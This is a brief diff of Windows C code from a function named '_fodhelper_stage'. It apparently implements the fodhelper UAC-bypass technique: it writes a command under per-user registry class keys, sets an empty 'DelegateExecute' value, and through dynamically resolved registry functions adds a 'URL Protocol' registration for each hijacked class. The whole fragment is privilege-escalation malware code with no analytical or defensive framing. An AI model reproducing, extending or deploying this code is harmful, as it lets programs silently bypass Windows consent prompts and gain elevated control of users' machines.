@@ -373,6 +373,7 @@ void _fodhelper_stage(const WCHAR* self, const WCHAR* args) {
     pRegSetValueExW(k, 0, 0, REG_SZ, (const BYTE*)cmd, (DWORD)((lstrlenW(cmd) + 1) * sizeof(WCHAR)));
         pRegSetValueExW(k, L"DelegateExecute", 0, REG_SZ, (const BYTE*)L"", sizeof(WCHAR));
         pRegCloseKey(k);
+        { WCHAR kc[256]; lstrcpyW(kc, L"SOFTWARE\\Classes\\"); lstrcatW(kc, cls[i]); HKEY k2; if (pRegCreateKeyExW(HKEY_CURRENT_USER, kc, 0, 0, 0, KEY_SET_VALUE, 0, &k2, 0) == ERROR_SUCCESS) { pRegSetValueExW(k2, L"URL Protocol", 0, REG_SZ, (const BYTE*)L"", sizeof(WCHAR)); pRegCloseKey(k2); } }
     }
 }
 
